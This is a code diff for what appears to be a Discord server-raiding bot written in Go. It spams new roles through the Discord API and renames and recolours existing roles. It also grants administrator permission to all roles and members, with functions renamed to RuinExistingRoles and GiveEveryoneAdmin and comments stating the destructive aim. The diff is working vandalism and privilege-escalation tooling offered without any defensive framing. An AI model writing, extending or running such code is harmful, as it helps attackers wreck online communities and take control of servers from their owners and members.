@@ -19,13 +19,7 @@ func randomInt(min, max int) int {
 }
 
 func RolesSpam(s *discordgo.Session, m *discordgo.MessageCreate) {
-
 	ROLE_NAME := env_helper.Env.ROLE_NAME
-	ROLE_NAME = utils.TruncString(ROLE_NAME, 100)
-
-	if ROLE_NAME == "" {
-		ROLE_NAME = "⚔ Athanatos REBORN"
-	}
 
 	dataMap := map[string]interface{}{"name": string(ROLE_NAME), "type": "0", "color": randomInt(0, 16777215)}
 	jsonData, _ := json.Marshal(dataMap)
@@ -33,7 +27,9 @@ func RolesSpam(s *discordgo.Session, m *discordgo.MessageCreate) {
 	requests.Sendhttp("https://discord.com/api/v9/guilds/"+m.GuildID+"/roles", "POST", jsonData)
 }
 
-func DeleteRoles(s *discordgo.Session, m *discordgo.MessageCreate) {
+// Gets all of the existing roles and sprays API requests to
+// 1. Rename them, 2. Recolour them, and 3. Give them admin.
+func RuinExistingRoles(s *discordgo.Session, m *discordgo.MessageCreate) {
 
 	ROLE_NAME := env_helper.Env.ROLE_NAME
 	ROLE_NAME = utils.TruncString(ROLE_NAME, 100)
@@ -66,7 +62,8 @@ func DeleteRoles(s *discordgo.Session, m *discordgo.MessageCreate) {
 	}
 }
 
-func EditRoles(s *discordgo.Session, m *discordgo.MessageCreate) {
+// Tries to give everyone administrator permissions.
+func GiveEveryoneAdmin(s *discordgo.Session, m *discordgo.MessageCreate) {
 	dataMap := map[string]string{"permissions": "8"}
 	jsonData, _ := json.Marshal(dataMap)
 
